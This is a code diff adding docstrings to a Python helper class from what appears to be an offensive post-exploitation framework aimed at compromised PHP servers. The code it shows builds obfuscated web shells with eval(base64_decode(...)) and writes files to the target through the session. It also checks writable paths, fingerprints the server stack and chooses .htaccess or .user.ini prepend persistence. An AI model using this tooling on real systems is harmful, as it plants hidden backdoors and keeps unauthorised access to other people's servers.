@@ -14,14 +14,19 @@ from core.framework.failure import FailureType, ProcedureError
 
 
 class PhpPostHelper:
+    """PHP session I/O, stack fingerprinting, and persistence method selection."""
+
     @staticmethod
     def escape_php(value: str) -> str:
+        """Escape backslashes and single quotes for embedding in PHP single-quoted strings."""
         return (value or "").replace("\\", "\\\\").replace("'", "\\'")
 
     def _opt(self, option) -> str:
+        """Read a module option object or plain string."""
         return str(option.value if hasattr(option, "value") else option or "").strip()
 
     def load_payload_module(self, import_path: str):
+        """Import a payload module and copy common listener options onto it."""
         normalized = import_path.replace("/", ".").strip(".")
         module_path = f"modules.{normalized}"
         mod = importlib.import_module(module_path)
@@ -39,6 +44,7 @@ class PhpPostHelper:
         return instance
 
     def generate_payload(self, payload_path: str) -> str:
+        """Run ``generate()`` on the payload module at ``payload_path``."""
         path = (payload_path or "").strip()
         if not path:
             raise ProcedureError(FailureType.ConfigurationError, "payload_path is required")
@@ -52,15 +58,18 @@ class PhpPostHelper:
 
     @staticmethod
     def embed_eval_payload(php_code: str) -> str:
+        """Wrap PHP source in ``eval(base64_decode(...))``."""
         b64 = base64.b64encode(php_code.encode("utf-8")).decode("ascii")
         return f'eval(base64_decode("{b64}"));'
 
     @staticmethod
     def php_shell_file(php_code: str) -> str:
+        """Build a ``<?php ... ?>`` file with an embedded eval payload."""
         body = PhpPostHelper.embed_eval_payload(php_code)
         return f"<?php {body} ?>\n"
 
     def php_write_file(self, remote_path: str, content: str, mode: Optional[int] = None) -> bool:
+        """Write bytes to ``remote_path`` via PHP ``file_put_contents`` over the session."""
         path = self.escape_php(remote_path)
         payload_b64 = base64.b64encode(content.encode("utf-8")).decode("ascii")
         chmod = ""
@@ -81,6 +90,7 @@ echo $ok ? 'KS_WRITE_OK' : 'KS_WRITE_FAIL';
         return result is not None and "KS_WRITE_OK" in result
 
     def php_is_writable(self, path: str) -> bool:
+        """Return whether the target path or its parent directory is writable."""
         php = f"""
 $p = '{self.escape_php(path)}';
 if (is_dir($p)) {{
@@ -96,10 +106,12 @@ if (is_dir($p)) {{
         return "KS_WRITABLE" in (result or "")
 
     def php_file_exists(self, path: str) -> bool:
+        """Remote ``file_exists`` check executed through the PHP session."""
         php = f"echo file_exists('{self.escape_php(path)}') ? 'KS_EXISTS' : 'KS_MISSING';"
         return "KS_EXISTS" in (self.cmd_execute(php) or "")
 
     def php_detect_stack(self, web_dir: str = "") -> dict:
+        """Probe SAPI, server software, and writable web roots on the target."""
         wd = self.escape_php(web_dir)
         php = f"""
 $web = '{wd}';
@@ -135,6 +147,7 @@ echo 'FPM_LIKE=' . ((stripos($sapi, 'fpm') !== false || stripos($server, 'nginx'
 
     @staticmethod
     def parse_stack_flags(stack: dict) -> dict:
+        """Normalize :meth:`php_detect_stack` key/value lines to booleans."""
         return {
             "web_dir": stack.get("WEB", ""),
             "sapi": stack.get("SAPI", ""),
@@ -148,6 +161,7 @@ echo 'FPM_LIKE=' . ((stripos($sapi, 'fpm') !== false || stripos($server, 'nginx'
         }
 
     def choose_prepend_methods(self, stack: dict, mode: str) -> list:
+        """Pick ``htaccess`` / ``user_ini`` persistence vectors for ``mode`` (incl. auto)."""
         flags = self.parse_stack_flags(stack)
         mode = (mode or "auto").lower()
         if mode == "htaccess":
@@ -175,6 +189,7 @@ echo 'FPM_LIKE=' . ((stripos($sapi, 'fpm') !== false || stripos($server, 'nginx'
         return methods
 
     def probe_php(self, name: str, php_snippet: str, expect_pattern: str) -> dict:
+        """Run a guarded PHP snippet and classify output as ok/blocked/error."""
         wrapped = f"""
 @error_reporting(0);
 ob_start();
